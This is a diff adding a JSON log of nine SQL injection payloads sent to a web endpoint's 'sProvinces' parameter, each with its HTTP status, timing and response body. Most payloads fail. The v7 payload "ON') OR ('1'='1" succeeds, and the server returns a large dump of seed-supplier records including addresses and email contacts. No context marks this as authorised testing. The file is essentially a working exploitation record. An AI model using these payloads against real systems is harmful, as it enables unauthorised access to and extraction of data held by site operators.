@@ -1,0 +1,68 @@
+{
+ "slice": "K",
+ "res": {
+  "v1": {
+   "v": "ON')",
+   "s": 200,
+   "len": 81,
+   "dt": 0.41,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON')\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "v2": {
+   "v": "ON'))",
+   "s": 200,
+   "len": 82,
+   "dt": 0.2,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON'))\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "v3": {
+   "v": "ON')) AND 1=1",
+   "s": 200,
+   "len": 90,
+   "dt": 0.19,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON')) AND 1=1\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "v4": {
+   "v": "ON')) OR 1=1",
+   "s": 200,
+   "len": 89,
+   "dt": 0.2,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON')) OR 1=1\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "v5": {
+   "v": "ON') OR 1=1-- -",
+   "s": 200,
+   "len": 92,
+   "dt": 0.16,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR 1=1-- -\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "v6": {
+   "v": "ON' OR '1'='1",
+   "s": 200,
+   "len": 90,
+   "dt": 0.33,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON' OR '1'='1\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "v7": {
+   "v": "ON') OR ('1'='1",
+   "s": 200,
+   "len": 97128,
+   "dt": 0.49,
+   "body": "{\"bOk\":true,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON') OR ('1'='1\",\"raOut\":[{\"SRC__key\":214,\"SRC_name\":\"A'Bunadh Seeds\",\"SRC_name_en\":\"A'Bunadh Seeds\",\"SRC_address\":\"Box 127\",\"SRC_addr_en\":\"Box 127\",\"SRC_city\":\"Cherhill\",\"SRC_prov\":\"AB\",\"SRC_postcode\":\"T0E 0J0\",\"SRC_email\":\"abunadhseeds@gmail.com\",\"SRC_web\":\"www.abunadhseeds.ca\",\"SRC_year_est\":2003,\"SRC_desc_en\":\"Offering over 1500 varieties of all common and uncommon, open-pollinated and heirloom seeds, grown for short season areas around the world. We are a 4th generational farm and seed grower. If we can grow it, so can you!\",\"SRC_desc_fr\""
+  },
+  "v8": {
+   "v": "ON')) UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12-- -",
+   "s": 200,
+   "len": 126,
+   "dt": 0.16,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON')) UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12-- -\",\"raOut\":[],\"raMeta\":[]}"
+  },
+  "v9": {
+   "v": "ON')) AND 1=2",
+   "s": 200,
+   "len": 90,
+   "dt": 0.16,
+   "body": "{\"bOk\":false,\"sOut\":\"\",\"sErr\":\"\",\"sLog\":\"sProvinces=ON')) AND 1=2\",\"raOut\":[],\"raMeta\":[]}"
+  }
+ }
+}
